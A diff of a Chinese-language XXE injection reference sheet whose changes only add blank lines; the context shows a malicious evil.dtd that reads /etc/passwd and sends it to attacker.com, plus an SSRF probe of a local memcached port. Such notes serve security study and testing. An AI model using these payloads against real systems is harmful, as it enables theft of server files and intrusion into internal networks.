@@ -1,4 +1,5 @@
 # XXE 注入实战参考
+
 - XXE 可触发 SSRF 探测内网 → `web-ssrf.md`
 - XXE 与反序列化组合利用 → `web-deser.md`
 
@@ -128,6 +129,7 @@ Blind XXE: 请求 → 不返回内容, 但服务端会发起外部请求
 ```
 
 **攻击者服务器上的 `evil.dtd`：**
+
 ```xml
 <!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % send "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.com/?data=%file;'>">
@@ -251,7 +253,9 @@ dict://127.0.0.1:11211/stat
 ```
 
 ---
+
 ## 相关参考
+
 - XXE 可触发 SSRF 探测内网 → `web-ssrf.md`
 - XXE 与反序列化组合利用 → `web-deser.md`
 
